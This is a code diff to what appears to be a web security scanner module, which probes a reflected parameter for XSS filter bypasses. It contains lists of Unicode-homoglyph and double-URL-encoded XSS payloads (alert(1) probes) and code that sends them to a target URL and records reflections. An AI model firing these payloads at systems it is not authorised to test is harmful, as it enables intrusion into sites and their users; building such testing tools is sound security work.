@@ -4,14 +4,14 @@ from __future__ import annotations
 
 import re
 from dataclasses import dataclass
-from urllib.parse import quote
+from urllib.parse import quote, unquote
 
 import httpx
 
 try:
-    from agents.untested import UntestedLog
+    from agents.own_payload import PayloadTester
 except ModuleNotFoundError:  # run with agents/ itself on the path
-    from untested import UntestedLog
+    from own_payload import PayloadTester
 
 
 # Unicode normalization / homoglyph
@@ -23,7 +23,7 @@ UNICODE_PAYLOADS = [
     "<img src=x one\u0072ror=alert(1)>",                       # U+0072 = r
 ]
 
-# Double URL encoding (%253C = < after two decodes)
+# Double URL encoding, as it looks on the wire (%253C = < after two decodes)
 DOUBLE_URL_PAYLOADS = [
     "%253Cscript%253Ealert(1)%253C/script%253E",
     "%253Cimg%2520src%253Dx%2520onerror%253Dalert(1)%253E",
@@ -58,10 +58,6 @@ ALL_ENCODING_PAYLOADS = (
 )
 
 
-def _double_url_encode(payload: str) -> str:
-    return quote(quote(payload, safe=""), safe="")
-
-
 @dataclass
 class EncodingFinding:
     type: str = "encoding_bypass"
@@ -74,7 +70,7 @@ class EncodingFinding:
     severity: str = "P2"
 
 
-class EncodingBypass(UntestedLog):
+class EncodingBypass(PayloadTester):
     """Tests encoding-based filter bypasses on a reflected parameter."""
 
     def __init__(self, session: httpx.Client | None = None):
@@ -98,9 +94,8 @@ class EncodingBypass(UntestedLog):
 
     def detect_double_decode(self, url: str, param: str) -> bool:
         """Returns True if the server double-decodes the parameter value."""
-        probe = _double_url_encode("<xsstest>")
         try:
-            resp = self.session.get(url, params={param: probe})
+            resp = self.ask(url, param, quote("<xsstest>", safe=""))  # the request adds the second encoding
             return "<xsstest>" in resp.text
         except Exception as exc:
             self.not_tested(f"double-decode probe on {param}", exc)
@@ -108,19 +103,15 @@ class EncodingBypass(UntestedLog):
 
     def _test(self, url: str, param: str, payload: str, technique: str) -> EncodingFinding | None:
         try:
-            resp = self.session.get(url, params={param: payload})
+            # The request encodes the value once itself.
+            resp = self.ask(url, param, unquote(payload) if technique == "double_url" else payload)
         except Exception as exc:
             self.not_tested(f"{technique} on {param}: {payload[:60]}", exc)
             return None
-        reflected = payload in resp.text or any(
-            c in resp.text for c in ["<script", "<img", "<svg", "onerror", "onload"]
-        )
-        if reflected:
-            idx = resp.text.find(payload[:10])
-            evidence = resp.text[max(0, idx - 60): idx + 120] if idx >= 0 else resp.text[:120]
+        if self.own_payload(url, param, payload, resp):
             return EncodingFinding(
                 url=url, param=param, payload=payload,
                 technique=technique, reflected=True,
-                evidence=evidence.replace("\n", "\\n"),
+                evidence=self.snippet(resp.text, payload),
             )
         return None
